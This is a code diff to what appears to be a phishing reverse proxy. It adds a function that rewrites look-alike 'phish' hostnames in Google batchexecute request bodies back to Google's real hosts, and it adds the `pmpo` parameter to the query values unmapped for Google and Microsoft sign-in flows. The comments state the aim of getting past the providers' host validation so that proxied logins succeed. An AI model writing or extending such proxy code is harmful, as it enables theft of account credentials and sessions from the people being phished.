@@ -322,6 +322,24 @@ function unmapUrl(value, map) {
   return out;
 }
 
+// Global variant for a free-text/urlencoded payload that embeds several URLs
+// (Google's batchexecute `f.req` carries `continue`/`followup`/`origin` as JSON
+// strings, percent-encoded around them). Google validates those values against
+// its own hosts, so every phish host in an upstream body must go back to the
+// real one. The host characters themselves are unreserved, so replacing the
+// bare host is safe even when the separators are still `%2F`-encoded.
+function unmapHostsInText(text, map) {
+  if (typeof text !== 'string' || !text || !map || !map.entries || !map.entries.length) return text;
+  let out = text;
+  const entries = map.entries.slice().sort((a, b) => String(b.phish).length - String(a.phish).length);
+  for (const e of entries) {
+    if (!e.phish || !e.orig) continue;
+    const re = new RegExp(escapeRegExp(e.phish) + (map.port && Number(map.port) !== 443 ? `(?:\\:${map.port})?` : ''), 'gi');
+    out = out.replace(re, e.orig);
+  }
+  return out;
+}
+
 // The same identifier-URI fix, but for an *inbound request* query. A page builds
 // MSAL's `/authorize?...&scope=https://outlook.<base>:8443/.default` and the
 // proxy forwards the path verbatim, so AAD sees our host. Unmap scope/resource
@@ -342,7 +360,7 @@ function rewriteRequestQuery(pathWithQuery, map) {
     // rewrite turns Google's valid `continue=accounts.google.com` into our
     // `accounts.<base>`, so unmap those params back upstream or the next hop
     // 400s. `next` and Microsoft's `redirect_uri` are handled the same way.
-    if ((key === 'continue' || key === 'followup' || key === 'next') && eq !== -1) {
+    if ((key === 'continue' || key === 'followup' || key === 'next' || key === 'pmpo') && eq !== -1) {
       // Value is usually percent-encoded (the `:` in the port is `%3A`), so
       // decode, unmap, re-encode.
       let dec = kv.slice(eq + 1);
@@ -938,6 +956,7 @@ module.exports = {
   rewriteAadScope,
   unmapScopeValue,
   unmapUrl,
+  unmapHostsInText,
   escapeText,
   escapeAttr,
   VOID,
